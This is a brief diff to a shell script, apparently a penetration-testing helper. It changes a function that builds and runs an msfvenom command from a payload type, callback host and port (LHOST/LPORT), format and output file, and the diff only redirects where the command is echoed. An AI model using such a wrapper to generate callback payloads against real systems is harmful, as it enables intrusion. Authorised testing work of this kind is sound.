@@ -94,7 +94,7 @@ generate_msfvenom_payload() {
         exitfunc_option="EXITFUNC=$payload_exitfunc"
     fi
     local command="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output $exitfunc_option"
-    echo "Executing command: $command" >> $trail_log
+    echo "Executing command: $command"
     eval $command >> $trail_log
 }
 
